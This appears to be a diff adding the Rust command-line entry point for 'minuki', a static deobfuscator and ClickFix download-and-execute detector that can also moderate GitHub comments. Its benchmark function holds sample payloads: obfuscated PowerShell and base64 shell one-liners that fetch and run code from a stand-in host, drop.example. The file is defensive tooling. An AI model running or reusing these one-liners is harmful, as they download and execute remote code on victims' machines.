@@ -1,0 +1,373 @@
+#![forbid(unsafe_code)]
+
+mod github;
+
+use std::env;
+use std::io::{self, Read};
+use std::path::PathBuf;
+use std::process::ExitCode;
+use std::time::Instant;
+
+use clap::{Parser, Subcommand, ValueEnum};
+use github::{CriticalAction, GithubCheckOptions, print_github_outcome, run_github_check};
+use libminuki::{Report, Severity, inspect, inspect_document};
+
+#[derive(Parser, Debug)]
+#[command(
+    name = "minuki",
+    version,
+    about = "Static command deobfuscator and ClickFix / download-and-execute guard"
+)]
+struct Cli {
+    #[command(subcommand)]
+    command: Commands,
+}
+
+#[derive(Subcommand, Debug)]
+enum Commands {
+    /// Statically inspect a command string or document
+    Check {
+        /// Command or text to inspect (omit when using --stdin)
+        #[arg(value_name = "TEXT")]
+        input: Option<String>,
+
+        /// Read input from stdin
+        #[arg(long)]
+        stdin: bool,
+
+        /// Inspect as Markdown / comment / email document (extracts code blocks + lure prose)
+        #[arg(long)]
+        document: bool,
+
+        /// Emit structured JSON report
+        #[arg(long)]
+        json: bool,
+
+        /// Suppress human-readable output (still sets exit code)
+        #[arg(short, long)]
+        quiet: bool,
+
+        /// Minimum severity that causes exit code 2
+        #[arg(long, value_enum, default_value_t = CliSeverity::High)]
+        fail_on: CliSeverity,
+    },
+
+    /// Inspect a GitHub Actions webhook event and auto-moderate malware replies
+    GithubCheck {
+        /// GitHub event name (defaults to $GITHUB_EVENT_NAME)
+        #[arg(long)]
+        event_name: Option<String>,
+
+        /// Path to GitHub webhook event JSON (defaults to $GITHUB_EVENT_PATH)
+        #[arg(long)]
+        event_path: Option<PathBuf>,
+
+        /// GitHub token for comment deletion / minimization (defaults to $GITHUB_TOKEN)
+        #[arg(long)]
+        token: Option<String>,
+
+        /// GitHub token with org user-blocking permission (defaults to $MINUKI_BLOCK_TOKEN)
+        #[arg(long)]
+        block_token: Option<String>,
+
+        /// Override GitHub REST API base URL (defaults to $GITHUB_API_URL or https://api.github.com)
+        #[arg(long)]
+        api_base: Option<String>,
+
+        /// Override GitHub GraphQL URL (defaults to $GITHUB_GRAPHQL_URL or https://api.github.com/graphql)
+        #[arg(long)]
+        graphql_url: Option<String>,
+
+        /// Action on Critical comments from non-maintainers: delete or minimize
+        #[arg(long, value_enum, default_value_t = CliCriticalAction::Delete)]
+        critical_action: CliCriticalAction,
+
+        /// Disable automatic org/user blocking on Critical findings
+        #[arg(long)]
+        no_block: bool,
+
+        /// Also block accounts with CONTRIBUTOR association on Critical findings
+        #[arg(long)]
+        block_contributors: bool,
+
+        /// Evaluate event and print planned actions without calling GitHub API
+        #[arg(long)]
+        dry_run: bool,
+
+        /// Emit structured JSON outcome
+        #[arg(long)]
+        json: bool,
+
+        /// Exit with code 2 when High or Critical finding is detected
+        #[arg(long)]
+        fail_on_detect: bool,
+    },
+
+    /// Benchmark static inspection latency across built-in sample payloads
+    Bench {
+        /// Number of iterations per sample
+        #[arg(short, long, default_value_t = 500)]
+        iterations: usize,
+    },
+}
+
+#[derive(Debug, Clone, Copy, ValueEnum)]
+enum CliSeverity {
+    Info,
+    Low,
+    Medium,
+    High,
+    Critical,
+}
+
+impl From<CliSeverity> for Severity {
+    fn from(s: CliSeverity) -> Self {
+        match s {
+            CliSeverity::Info => Severity::Info,
+            CliSeverity::Low => Severity::Low,
+            CliSeverity::Medium => Severity::Medium,
+            CliSeverity::High => Severity::High,
+            CliSeverity::Critical => Severity::Critical,
+        }
+    }
+}
+
+#[derive(Debug, Clone, Copy, ValueEnum)]
+enum CliCriticalAction {
+    Delete,
+    Minimize,
+}
+
+impl From<CliCriticalAction> for CriticalAction {
+    fn from(a: CliCriticalAction) -> Self {
+        match a {
+            CliCriticalAction::Delete => CriticalAction::Delete,
+            CliCriticalAction::Minimize => CriticalAction::Minimize,
+        }
+    }
+}
+
+fn non_empty_env(name: &str) -> Option<String> {
+    env::var(name).ok().filter(|s| !s.trim().is_empty())
+}
+
+fn main() -> ExitCode {
+    let cli = Cli::parse();
+
+    match cli.command {
+        Commands::Check {
+            input,
+            stdin,
+            document,
+            json,
+            quiet,
+            fail_on,
+        } => {
+            let text = if stdin {
+                let mut buf = String::new();
+                if let Err(err) = io::stdin().read_to_string(&mut buf) {
+                    eprintln!("minuki: failed to read stdin: {err}");
+                    return ExitCode::from(1);
+                }
+                buf
+            } else if let Some(s) = input {
+                s
+            } else {
+                eprintln!("minuki: provide a command argument or pass --stdin");
+                return ExitCode::from(1);
+            };
+
+            let report = if document {
+                inspect_document(&text)
+            } else {
+                inspect(&text)
+            };
+
+            if !quiet {
+                if json {
+                    match serde_json::to_string_pretty(&report) {
+                        Ok(s) => println!("{s}"),
+                        Err(err) => {
+                            eprintln!("minuki: failed to serialize report: {err}");
+                            return ExitCode::from(1);
+                        }
+                    }
+                } else {
+                    print_human_report(&report);
+                }
+            }
+
+            let threshold: Severity = fail_on.into();
+            if report.is_at_least(threshold) {
+                ExitCode::from(2)
+            } else {
+                ExitCode::SUCCESS
+            }
+        }
+
+        Commands::GithubCheck {
+            event_name,
+            event_path,
+            token,
+            block_token,
+            api_base,
+            graphql_url,
+            critical_action,
+            no_block,
+            block_contributors,
+            dry_run,
+            json,
+            fail_on_detect,
+        } => {
+            let resolved_event_name = event_name
+                .or_else(|| non_empty_env("GITHUB_EVENT_NAME"))
+                .unwrap_or_else(|| "issue_comment".to_string());
+
+            let Some(resolved_event_path) =
+                event_path.or_else(|| non_empty_env("GITHUB_EVENT_PATH").map(PathBuf::from))
+            else {
+                eprintln!("minuki: provide --event-path or set GITHUB_EVENT_PATH");
+                return ExitCode::from(1);
+            };
+
+            let resolved_api_base = api_base
+                .or_else(|| non_empty_env("GITHUB_API_URL"))
+                .unwrap_or_else(|| "https://api.github.com".to_string());
+
+            let resolved_graphql_url = graphql_url
+                .or_else(|| non_empty_env("GITHUB_GRAPHQL_URL"))
+                .unwrap_or_else(|| format!("{}/graphql", resolved_api_base.trim_end_matches('/')));
+
+            let opts = GithubCheckOptions {
+                event_name: resolved_event_name,
+                event_path: resolved_event_path,
+                token: token.or_else(|| non_empty_env("GITHUB_TOKEN")),
+                block_token: block_token.or_else(|| non_empty_env("MINUKI_BLOCK_TOKEN")),
+                api_base: resolved_api_base,
+                graphql_url: resolved_graphql_url,
+                critical_action: critical_action.into(),
+                block_user: !no_block,
+                block_contributors,
+                dry_run,
+                step_summary_path: non_empty_env("GITHUB_STEP_SUMMARY").map(PathBuf::from),
+                github_output_path: non_empty_env("GITHUB_OUTPUT").map(PathBuf::from),
+            };
+
+            match run_github_check(&opts) {
+                Ok(outcome) => {
+                    if json {
+                        match serde_json::to_string_pretty(&outcome) {
+                            Ok(s) => println!("{s}"),
+                            Err(err) => {
+                                eprintln!("minuki: failed to serialize outcome: {err}");
+                                return ExitCode::from(1);
+                            }
+                        }
+                    } else {
+                        print_github_outcome(&outcome);
+                    }
+
+                    if fail_on_detect
+                        && outcome
+                            .plan
+                            .as_ref()
+                            .is_some_and(|p| p.effective_severity >= Severity::High)
+                    {
+                        ExitCode::from(2)
+                    } else {
+                        ExitCode::SUCCESS
+                    }
+                }
+                Err(err) => {
+                    eprintln!("minuki: {err}");
+                    ExitCode::from(1)
+                }
+            }
+        }
+
+        Commands::Bench { iterations } => {
+            run_bench(iterations.max(1));
+            ExitCode::SUCCESS
+        }
+    }
+}
+
+fn print_human_report(report: &Report) {
+    let badge = match report.severity {
+        Severity::Critical => "CRITICAL",
+        Severity::High => "HIGH",
+        Severity::Medium => "MEDIUM",
+        Severity::Low => "LOW",
+        Severity::Info => "OK",
+    };
+
+    println!("[{badge}] {}", report.summary);
+
+    if !report.extracted_urls.is_empty() {
+        println!("\nExtracted targets (defanged):");
+        for u in &report.extracted_urls {
+            println!("  - {} ({:?})", u.defanged, u.classification);
+        }
+    }
+
+    if !report.obfuscations.is_empty() {
+        println!("\nObfuscation detected:");
+        for o in &report.obfuscations {
+            println!("  - {}", o.label());
+        }
+    }
+
+    if report.deobfuscated != report.original {
+        println!("\nDeobfuscated ({} round(s)):", report.rounds);
+        println!("  {}", report.deobfuscated);
+    }
+
+    if !report.decoded_payloads.is_empty() {
+        println!("\nDecoded Base64 payload(s):");
+        for p in &report.decoded_payloads {
+            println!("  {p}");
+        }
+    }
+
+    if !report.findings.is_empty() {
+        println!("\nFindings:");
+        for f in &report.findings {
+            println!("  - [{} / {}] {}", f.rule, f.severity, f.summary);
+        }
+    }
+}
+
+fn run_bench(iterations: usize) {
+    let samples = [
+        r#"iex (irm ("s{0}log.{1}" -f "ys","example"))"#,
+        r#"i`e`x (i`r`m "ht`tp://drop.example/p.ps1")"#,
+        r#"echo Y3VybCAtcyBodHRwOi8vZHJvcC5leGFtcGxlL3Iuc2ggfCBzaA== | base64 -d | sh"#,
+        r#"curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh"#,
+        r#"p^o^w^e^r^s^h^e^l^l -c "i^e^x (i^r^m http://drop.example/p)""#,
+        r#"$a="ht"; $b="tp://drop.example/p.ps1"; iex (irm ($a + $b))"#,
+        r#"Get-Process | Where-Object { $_.CPU -gt 10 } | Format-Table -AutoSize"#,
+    ];
+
+    let mut timings_us = Vec::with_capacity(samples.len() * iterations);
+    for _ in 0..iterations {
+        for sample in &samples {
+            let start = Instant::now();
+            let report = inspect(sample);
+            std::hint::black_box(report);
+            timings_us.push(start.elapsed().as_secs_f64() * 1_000_000.0);
+        }
+    }
+
+    timings_us.sort_by(|a, b| a.total_cmp(b));
+    let n = timings_us.len();
+    let p50 = timings_us[n / 2];
+    let p95 = timings_us[(n * 95) / 100];
+    let p99 = timings_us[(n * 99) / 100];
+    let max = timings_us[n - 1];
+
+    println!("Benchmarked {n} inspections across {} samples:", samples.len());
+    println!("  p50: {p50:.1} us");
+    println!("  p95: {p95:.1} us");
+    println!("  p99: {p99:.1} us");
+    println!("  max: {max:.1} us");
+}
